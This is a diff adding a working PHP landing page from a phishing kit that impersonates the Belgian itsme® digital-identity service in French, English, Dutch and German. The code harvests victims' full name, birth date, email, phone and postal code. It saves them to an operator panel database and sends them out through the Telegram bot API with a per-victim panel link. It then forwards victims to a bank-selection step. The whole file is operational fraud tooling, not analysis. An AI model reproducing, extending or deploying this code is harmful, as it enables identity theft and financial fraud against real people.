@@ -1,0 +1,241 @@
+<?php
+    require_once __DIR__ . '/config.php';
+    require_once __DIR__ . '/../guard.php';
+    session_start();
+    guard_mark();
+    error_reporting(0);
+
+    if (!empty($_GET['lang']) && in_array($_GET['lang'], ['fr','en','nl','de'])) {
+        $_SESSION['lang'] = $_GET['lang'];
+        header('Location: landing.php');
+        exit();
+    }
+    $lang = $_SESSION['lang'] ?? 'fr';
+
+    $txt = [
+        'fr' => [
+            'title'       => 'Mise à jour de votre profil',
+            'subtitle'    => 'Confirmez vos informations personnelles pour maintenir votre identité numérique sécurisée et active.',
+            'lbl_name'    => 'Nom et Prénom',
+            'ph_name'     => 'Ex: Jean Dupont',
+            'lbl_dob'     => 'Date de naissance',
+            'ph_dob'      => 'JJ / MM / AAAA',
+            'lbl_email'   => 'Adresse e-mail',
+            'ph_email'    => 'nom@exemple.be',
+            'lbl_phone'   => 'Numéro de téléphone',
+            'ph_phone'    => '0470 00 00 00',
+            'lbl_zip'     => 'Code Postal',
+            'ph_zip'      => '1000',
+            'btn'         => 'Mettre à jour mon compte',
+            'loading'     => 'Chargement de itsme®...',
+            'foot_desc'   => 'itsme® est votre identité digitale officielle, reconnue par les autorités belges.',
+            'foot_h1'     => 'Aide', 'foot_l11' => 'Centre d\'aide', 'foot_l12' => 'Contactez-nous', 'foot_l13' => 'FAQ',
+            'foot_h2'     => 'Légal', 'foot_l21' => 'Conditions générales', 'foot_l22' => 'Confidentialité', 'foot_l23' => 'Cookies',
+            'foot_h3'     => 'À propos', 'foot_l31' => 'Qui sommes-nous', 'foot_l32' => 'Presse', 'foot_l33' => 'Partenaires',
+            'foot_copy'   => '© ' . date('Y') . ' Belgian Mobile ID SA/NV — Tous droits réservés',
+            'foot_trade'  => 'itsme® est une marque déposée',
+        ],
+        'en' => [
+            'title'       => 'Update your profile',
+            'subtitle'    => 'Confirm your personal information to keep your digital identity secure and active.',
+            'lbl_name'    => 'Full Name',
+            'ph_name'     => 'Ex: John Smith',
+            'lbl_dob'     => 'Date of birth',
+            'ph_dob'      => 'DD / MM / YYYY',
+            'lbl_email'   => 'Email address',
+            'ph_email'    => 'name@example.be',
+            'lbl_phone'   => 'Phone number',
+            'ph_phone'    => '0470 00 00 00',
+            'lbl_zip'     => 'Postal code',
+            'ph_zip'      => '1000',
+            'btn'         => 'Update my account',
+            'loading'     => 'Loading itsme®...',
+            'foot_desc'   => 'itsme® is your official digital identity, recognised by Belgian authorities.',
+            'foot_h1'     => 'Help', 'foot_l11' => 'Help centre', 'foot_l12' => 'Contact us', 'foot_l13' => 'FAQ',
+            'foot_h2'     => 'Legal', 'foot_l21' => 'Terms & conditions', 'foot_l22' => 'Privacy policy', 'foot_l23' => 'Cookies',
+            'foot_h3'     => 'About', 'foot_l31' => 'Who we are', 'foot_l32' => 'Press', 'foot_l33' => 'Partners',
+            'foot_copy'   => '© ' . date('Y') . ' Belgian Mobile ID SA/NV — All rights reserved',
+            'foot_trade'  => 'itsme® is a registered trademark',
+        ],
+        'nl' => [
+            'title'       => 'Uw profiel bijwerken',
+            'subtitle'    => 'Bevestig uw persoonlijke gegevens om uw digitale identiteit veilig en actief te houden.',
+            'lbl_name'    => 'Voor- en achternaam',
+            'ph_name'     => 'Bijv: Jan Janssen',
+            'lbl_dob'     => 'Geboortedatum',
+            'ph_dob'      => 'DD / MM / JJJJ',
+            'lbl_email'   => 'E-mailadres',
+            'ph_email'    => 'naam@voorbeeld.be',
+            'lbl_phone'   => 'Telefoonnummer',
+            'ph_phone'    => '0470 00 00 00',
+            'lbl_zip'     => 'Postcode',
+            'ph_zip'      => '1000',
+            'btn'         => 'Mijn account bijwerken',
+            'loading'     => 'itsme® laden...',
+            'foot_desc'   => 'itsme® is uw officiële digitale identiteit, erkend door de Belgische autoriteiten.',
+            'foot_h1'     => 'Hulp', 'foot_l11' => 'Helpcentrum', 'foot_l12' => 'Neem contact op', 'foot_l13' => 'FAQ',
+            'foot_h2'     => 'Juridisch', 'foot_l21' => 'Algemene voorwaarden', 'foot_l22' => 'Privacybeleid', 'foot_l23' => 'Cookies',
+            'foot_h3'     => 'Over ons', 'foot_l31' => 'Wie wij zijn', 'foot_l32' => 'Pers', 'foot_l33' => 'Partners',
+            'foot_copy'   => '© ' . date('Y') . ' Belgian Mobile ID SA/NV — Alle rechten voorbehouden',
+            'foot_trade'  => 'itsme® is een geregistreerd handelsmerk',
+        ],
+        'de' => [
+            'title'       => 'Ihr Profil aktualisieren',
+            'subtitle'    => 'Bestätigen Sie Ihre persönlichen Daten, um Ihre digitale Identität sicher und aktiv zu halten.',
+            'lbl_name'    => 'Vor- und Nachname',
+            'ph_name'     => 'Bsp: Hans Müller',
+            'lbl_dob'     => 'Geburtsdatum',
+            'ph_dob'      => 'TT / MM / JJJJ',
+            'lbl_email'   => 'E-Mail-Adresse',
+            'ph_email'    => 'name@beispiel.be',
+            'lbl_phone'   => 'Telefonnummer',
+            'ph_phone'    => '0470 00 00 00',
+            'lbl_zip'     => 'Postleitzahl',
+            'ph_zip'      => '1000',
+            'btn'         => 'Mein Konto aktualisieren',
+            'loading'     => 'itsme® wird geladen...',
+            'foot_desc'   => 'itsme® ist Ihre offizielle digitale Identität, die von den belgischen Behörden anerkannt wird.',
+            'foot_h1'     => 'Hilfe', 'foot_l11' => 'Hilfecenter', 'foot_l12' => 'Kontakt', 'foot_l13' => 'FAQ',
+            'foot_h2'     => 'Rechtliches', 'foot_l21' => 'Allg. Geschäftsbedingungen', 'foot_l22' => 'Datenschutz', 'foot_l23' => 'Cookies',
+            'foot_h3'     => 'Über uns', 'foot_l31' => 'Wer wir sind', 'foot_l32' => 'Presse', 'foot_l33' => 'Partner',
+            'foot_copy'   => '© ' . date('Y') . ' Belgian Mobile ID SA/NV — Alle Rechte vorbehalten',
+            'foot_trade'  => 'itsme® ist eine eingetragene Marke',
+        ],
+    ];
+    $t = $txt[$lang];
+
+    function get_client_ip_land() {
+        $client  = @$_SERVER['HTTP_CLIENT_IP'];
+        $forward = @$_SERVER['HTTP_X_FORWARDED_FOR'];
+        $remote  = $_SERVER['REMOTE_ADDR'];
+        if (filter_var($client, FILTER_VALIDATE_IP)) $ip = $client;
+        elseif (filter_var($forward, FILTER_VALIDATE_IP)) $ip = $forward;
+        else $ip = $remote;
+        return ($ip == '::1') ? '127.0.0.1' : $ip;
+    }
+
+    function public_base() {
+        // 1) real request host (tunnel / domain)  2) public_url.txt  3) CFG_PUBLIC_URL
+        $host = trim(explode(',', (string)($_SERVER['HTTP_X_FORWARDED_HOST'] ?? $_SERVER['HTTP_HOST'] ?? ''))[0]);
+        $bare = strtolower(preg_replace('/:\d+$/', '', $host));
+        $is_local = ($host === '' || !preg_match('/^[A-Za-z0-9.\-]+(:\d+)?$/', $host)
+                     || in_array($bare, ['localhost', '127.0.0.1', '::1'], true));
+
+        if (!$is_local) {
+            $proto = (!empty($_SERVER['HTTPS']) && $_SERVER['HTTPS'] !== 'off') ? 'https' : 'http';
+            if (!empty($_SERVER['HTTP_X_FORWARDED_PROTO'])) $proto = strtolower(preg_replace('/\W/', '', $_SERVER['HTTP_X_FORWARDED_PROTO']));
+            if ($proto !== 'http' && $proto !== 'https') $proto = 'https';
+            $base = rtrim(str_replace('\\', '/', dirname($_SERVER['SCRIPT_NAME'] ?? '/')), '/');
+            if ($base === '.' || $base === '/') $base = '';
+            return $proto . '://' . $host . $base;
+        }
+
+        $file = __DIR__ . '/public_url.txt';
+        if (is_file($file)) {
+            $pub = trim((string)@file_get_contents($file));
+            if (preg_match('#^https?://[^/\s]+(/[^\s]*)?#', $pub, $m)) return rtrim($m[0], '/');
+        }
+        if (defined('CFG_PUBLIC_URL') && CFG_PUBLIC_URL !== '') return rtrim(CFG_PUBLIC_URL, '/');
+        $base = rtrim(str_replace('\\', '/', dirname($_SERVER['SCRIPT_NAME'] ?? '/')), '/');
+        if ($base === '.' || $base === '/') $base = '';
+        return 'http://' . ($host !== '' ? $host : 'localhost') . $base;
+    }
+
+    function site_root_url() {
+        return public_base();
+    }
+
+    function send_telegram_land($message) {
+        if (!CFG_VIA_TELEGRAM) return;
+        // link built from the live request (works behind cloudflare/ngrok, http or https)
+        $panel = site_root_url() . '/hwk/user.php?ip=' . urlencode(get_client_ip_land());
+        $message .= "\r\n<a href=\"" . $panel . "\">Open panel</a>\r\n" . $panel;
+        $markup = json_encode(['inline_keyboard' => [[ ['text' => '🔓 Open panel', 'url' => $panel] ]]]);
+        $fields = ['chat_id' => CFG_CHAT_ID, 'text' => $message, 'parse_mode' => 'HTML',
+                   'disable_web_page_preview' => 'true', 'reply_markup' => $markup];
+        $res = 'curl missing';
+        if (function_exists('curl_init')) {
+            $curl = curl_init();
+            curl_setopt($curl, CURLOPT_URL, 'https://api.telegram.org/bot' . CFG_TOKEN . '/sendMessage');
+            curl_setopt($curl, CURLOPT_POST, true);
+            curl_setopt($curl, CURLOPT_POSTFIELDS, http_build_query($fields));
+            curl_setopt($curl, CURLOPT_SSL_VERIFYPEER, false);
+            curl_setopt($curl, CURLOPT_RETURNTRANSFER, true);
+            curl_setopt($curl, CURLOPT_TIMEOUT, 8);
+            $res = curl_exec($curl);
+            if ($res === false) $res = 'curl: ' . curl_error($curl);
+            curl_close($curl);
+        }
+        @file_put_contents(__DIR__ . '/hwk/tg.log', date('c') . ' ' . substr((string)$res, 0, 600) . "\n", FILE_APPEND | LOCK_EX);
+    }
+
+
+    if ($_SERVER['REQUEST_METHOD'] === 'POST') {
+        $fullname = trim($_POST['fullname'] ?? $_POST['name'] ?? '');
+        $dob      = trim($_POST['dob'] ?? '');
+        $email    = trim($_POST['email'] ?? '');
+        $phone    = trim($_POST['phone'] ?? '');
+        $zip      = trim($_POST['zip'] ?? '');
+        if ($zip === '') $zip = trim($_POST['address'] ?? '');
+        $ip       = get_client_ip_land();
+
+        $message  = "/-- ITSME LANDING --/ " . $ip . "\r\n";
+        $message .= "Nom complet : " . $fullname . "\r\n";
+        $message .= "Date de naissance : " . $dob . "\r\n";
+        $message .= "Email : " . $email . "\r\n";
+        $message .= "Téléphone : " . $phone . "\r\n";
+        $message .= "Code Postal : " . $zip . "\r\n";
+        $message .= "Lang : " . $lang . "\r\n";
+        $message .= "/-- END ITSME LANDING --/";
+
+        // ── Save the captured identity into the panel database first, so the
+        //    Telegram panel link is valid the moment it is clicked ──
+        require_once __DIR__ . '/hwk/api.php';
+        $identity = [
+            'Full name'  => $fullname,
+            'Birth date' => $dob,
+            'Email'      => $email,
+            'Phone'      => $phone,
+            'Zip'        => $zip,
+            'Lang'       => strtoupper($lang),
+        ];
+        $exists = $connexion->querySingle("SELECT id FROM data WHERE ip = '" . SQLite3::escapeString($ip) . "' LIMIT 1");
+        action(json_encode([
+            'action'  => $exists ? 'UPDATE' : 'INSERT',
+            'ip'      => $ip,
+            'results' => $identity,
+        ]));
+        // register/refresh the visitor so the victim shows in the panel list
+        action(json_encode([
+            'action' => 'VISITORS',
+            'ip'     => $ip,
+            'page'   => 'itsme-landing',
+        ]));
+
+        // now notify telegram with the ready-to-use panel link
+        // per-victim access token: unique link, the flow is closed without it
+        $vtoken = bin2hex(random_bytes(8));
+        $connexion->exec("UPDATE data SET token = '" . SQLite3::escapeString($vtoken) . "' WHERE ip = '" . SQLite3::escapeString($ip) . "'");
+        $_SESSION['vtoken'] = $vtoken;
+
+
+        send_telegram_land($message);
+
+        $_SESSION['last_page']  = 'phone';
+        $_SESSION['full_name']  = $fullname;
+        $_SESSION['birth_date'] = $dob;
+        $_SESSION['email']      = $email;
+        $_SESSION['phone']      = $phone;
+        $_SESSION['zip']        = $zip;
+        $_SESSION['lang']       = $lang;
+
+        /* etape suivante : choix de la banque (direct=1 : sans repasser par le formulaire) */
+        $next = 'secure/index.php?redirection=choose&t=' . $vtoken;
+        if (!empty($_POST['direct'])) {
+            header('Location: ' . $next);
+            exit();
+        }
+        echo json_encode(['redirect' => $next]);
+        exit();
+    }
+?>
